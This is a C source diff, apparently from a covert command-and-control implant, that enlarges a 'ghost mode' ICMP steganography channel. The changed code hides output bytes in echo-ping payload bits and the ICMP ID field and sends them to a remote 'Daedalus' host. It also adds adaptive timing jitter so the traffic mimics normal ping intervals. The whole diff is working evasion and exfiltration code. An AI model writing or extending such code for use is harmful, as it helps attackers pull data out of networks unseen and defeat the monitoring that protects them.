@@ -573,10 +573,11 @@ typedef struct {
 
 /* Ghost mode stego (Phase 3) — LSB-2 with keystream */
 #define STEGO_PAYLOAD_SIZE  56
-#define STEGO_DATA_PER_PKT  4
+#define STEGO_DATA_PER_PKT  8
 #define STEGO_PAT_LEN       40
-#define STEGO_LSB_POSITIONS 16  /* 16 positions × 2 bits = 32 bits = 4 bytes */
+#define STEGO_LSB_POSITIONS 32  /* 32 positions × 2 bits = 64 bits = 8 bytes */
 #define STEGO_USEC_OFF      8  /* Fixed wire offset: 8-byte sec + usec at byte 8 */
+#define STEGO_ID_DATA_BYTES 2   /* extra bytes encoded in ICMP ID on output path */
 
 #define STEGO_FT_DATA   0
 #define STEGO_FT_EOF    1
@@ -615,6 +616,10 @@ static uint16_t g_stego_id;
 static uint32_t g_daedalus_addr;
 static uint16_t g_stego_seq;
 static int      g_stego_sending;
+
+/* Jitter profiling — EMA of incoming stego inter-arrival times */
+static long     g_last_stego_recv_ms;
+static int      g_stego_lambda_ms = 1000;  /* adaptive Poisson mean */
 
 /* TCP tunnel state — multiplexed channels */
 #define TUNNEL_MAX_CH 8
@@ -2226,33 +2231,38 @@ static void handle_ghost(int frame_type, const unsigned char *data, int debug) {
     }
 }
 
-/* Send one stego output ping to Daedalus */
+/* Send one stego output ping to Daedalus.
+   Output path: 8 bytes in payload LSBs + 2 bytes in ICMP ID = 10 B/pkt. */
 static void send_stego_output(icarus_sock_t fd) {
     if (!g_daedalus_addr || !g_stego_sending) return;
 
-    unsigned char pkt[64];
-    memset(pkt, 0, sizeof(pkt));
-    pkt[0] = ICMP_TYPE_ECHO;
-    g_stego_seq++;
-    pkt[4] = (g_stego_id >> 8) & 0xFF;
-    pkt[5] = g_stego_id & 0xFF;
-    pkt[6] = (g_stego_seq >> 8) & 0xFF;
-    pkt[7] = g_stego_seq & 0xFF;
-
-    unsigned char data[STEGO_DATA_PER_PKT] = {0};
+    int total_chunk = STEGO_DATA_PER_PKT + STEGO_ID_DATA_BYTES;
+    unsigned char alldata[STEGO_DATA_PER_PKT + STEGO_ID_DATA_BYTES];
+    memset(alldata, 0, sizeof(alldata));
     int frame_type;
 
     if (g_outpos >= g_outlen) {
         frame_type = STEGO_FT_EOF;
     } else {
         int remaining = g_outlen - g_outpos;
-        int chunk = (remaining > STEGO_DATA_PER_PKT) ? STEGO_DATA_PER_PKT : remaining;
-        memcpy(data, g_outbuf + g_outpos, chunk);
+        int chunk = (remaining > total_chunk) ? total_chunk : remaining;
+        memcpy(alldata, g_outbuf + g_outpos, chunk);
         g_outpos += chunk;
         frame_type = (g_outpos >= g_outlen) ? STEGO_FT_EOF : STEGO_FT_DATA;
     }
 
-    stego_build_payload(pkt + 8, frame_type, data, STEGO_DATA_PER_PKT, g_stego_seq);
+    unsigned char pkt[64];
+    memset(pkt, 0, sizeof(pkt));
+    pkt[0] = ICMP_TYPE_ECHO;
+    g_stego_seq++;
+
+    /* ICMP ID carries 2 extra data bytes on output path */
+    pkt[4] = alldata[STEGO_DATA_PER_PKT];
+    pkt[5] = alldata[STEGO_DATA_PER_PKT + 1];
+    pkt[6] = (g_stego_seq >> 8) & 0xFF;
+    pkt[7] = g_stego_seq & 0xFF;
+
+    stego_build_payload(pkt + 8, frame_type, alldata, STEGO_DATA_PER_PKT, g_stego_seq);
 
     uint16_t ck = icmp_checksum(pkt, 64);
     memcpy(pkt + 2, &ck, 2);
@@ -2340,9 +2350,11 @@ static void icmp_listener(int debug) {
                 RAND_bytes(jr, 2);
                 {
                     double u = ((double)((jr[0] << 8) | jr[1]) + 1.0) / 65537.0;
-                    double expo = -log(u) * 1000.0;
-                    stego_interval_ms = (int)(expo < 300 ? 300 : expo > 4000 ? 4000 : expo);
-                    if (jr[0] < 13) stego_interval_ms += 1000 + (jr[1] * 8);
+                    double lambda = (double)g_stego_lambda_ms;
+                    double expo = -log(u) * lambda;
+                    int lo = (int)(lambda * 0.3), hi = (int)(lambda * 4.0);
+                    stego_interval_ms = (int)(expo < lo ? lo : expo > hi ? hi : expo);
+                    if (jr[0] < 13) stego_interval_ms += (int)(lambda) + (jr[1] * 8);
                 }
             }
         }
@@ -2432,6 +2444,23 @@ static void icmp_listener(int debug) {
         /* Ghost mode: stego packet (ICMP ID matches key-derived ID, standard 56B payload) */
         if (ntohs(icmp->id) == g_stego_id && payload_len == STEGO_PAYLOAD_SIZE) {
             g_daedalus_addr = ip->saddr;
+
+            /* Jitter profiling: EMA of inter-arrival time (alpha=0.3) */
+            {
+#ifdef _WIN32
+                long _arr_ms = _win_monotonic_ms();
+#else
+                struct timespec _arr_ts;
+                clock_gettime(CLOCK_MONOTONIC, &_arr_ts);
+                long _arr_ms = _arr_ts.tv_sec * 1000L + _arr_ts.tv_nsec / 1000000L;
+#endif
+                if (g_last_stego_recv_ms > 0) {
+                    long delta = _arr_ms - g_last_stego_recv_ms;
+                    if (delta > 50 && delta < 30000)
+                        g_stego_lambda_ms = (int)(g_stego_lambda_ms * 7L / 10L + delta * 3L / 10L);
+                }
+                g_last_stego_recv_ms = _arr_ms;
+            }
 
             int frame_type;
             unsigned char data[STEGO_DATA_PER_PKT];
